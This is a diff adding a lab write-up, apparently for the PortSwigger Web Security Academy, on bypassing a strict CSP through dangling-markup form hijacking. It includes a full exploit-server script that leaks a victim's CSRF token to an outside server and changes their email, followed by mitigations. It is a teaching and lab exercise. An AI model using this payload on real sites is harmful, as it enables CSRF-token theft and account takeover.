@@ -755,3 +755,61 @@ Mitigation:
 · Never place user input directly into javascript: URLs.
 · Use strict CSP that disallows javascript: URIs.
 · Apply context-aware output encoding.
+
+
+## 🧪 Lab 26: Reflected XSS protected by very strict CSP, with dangling markup attack (Practitioner Level)
+
+Concept: 
+The application has a very strict CSP blocking inline/external scripts, reflects input in the email query parameter on /my-account, and requires a CSRF token to change the email. To solve the lab, we use HTML injection (Form Hijacking / Dangling Markup) to leak the CSRF token to our Exploit Server, then use that token to change the victim's email to hacker@evil-user.net.
+
+Why CSP didn't stop it: 
+CSP only blocks JavaScript execution, not HTML injection or form submissions. By using formaction + formmethod="get", we hijacked the original form (which contains the CSRF token) to send the token to our server in the URL. The actual JS payload ran on the Exploit Server's origin, which is outside the lab's CSP.
+
+Methodology:
+
+    Logged in as wiener:peter and inspected the email change form; noticed a hidden csrf token and client-side type="email" validation.
+    Found that ?email= on /my-account reflects unsanitized HTML (escaped quotes closed the input).
+    Bypassed client-side validation using a valid email prefix (foo@example.com">...).
+    Injected a <button formaction="https://EXPLOIT-SERVER/exploit" formmethod="get">Click me</button> to hijack the form and leak the CSRF token via GET query params when the victim clicks.
+    Exploit Server script Stage 1 (no csrf param): Redirect victim to the injected /my-account?email=... URL.
+    Victim bot clicks "Click me", sending csrf token to Exploit Server in URL.
+    Exploit Server script Stage 2 (with csrf param): Dynamically create and submit a POST form to /my-account/change-email with csrf and email=hacker@evil-user.net.
+
+
+
+Exploit Server Payload:
+```html
+<body>
+<script>
+const academyFrontend = "https://YOUR-LAB-ID.web-security-academy.net/";
+const exploitServer = "https://YOUR-EXPLOIT-SERVER-ID.exploit-server.net/exploit";
+
+const url = new URL(location);
+const csrf = url.searchParams.get('csrf');
+
+if (csrf) {
+    const form = document.createElement('form');
+    const email = document.createElement('input');
+    const token = document.createElement('input');
+    token.name = 'csrf';
+    token.value = csrf;
+    email.name = 'email';
+    email.value = 'hacker@evil-user.net';
+    form.method = 'post';
+    form.action = academyFrontend + 'my-account/change-email';
+    form.append(email);
+    form.append(token);
+    document.documentElement.append(form);
+    form.submit();
+} else {
+    const payload = 'foo@example.com"></form><form class="login-form" name="change-email-form" action="' + exploitServer + '" method="GET"><button class="button" type="submit">Click me</button>';
+    location = academyFrontend + 'my-account?email=' + encodeURIComponent(payload);
+}
+</script>
+</body>
+You sent
+Key Takeaway:
+
+· Strict CSP without form-action 'self' does not prevent form hijacking/dangling markup.
+· Client-side email validation is not a security control.
+· Always encode quotes (") and use form-action 'self' in CSP.
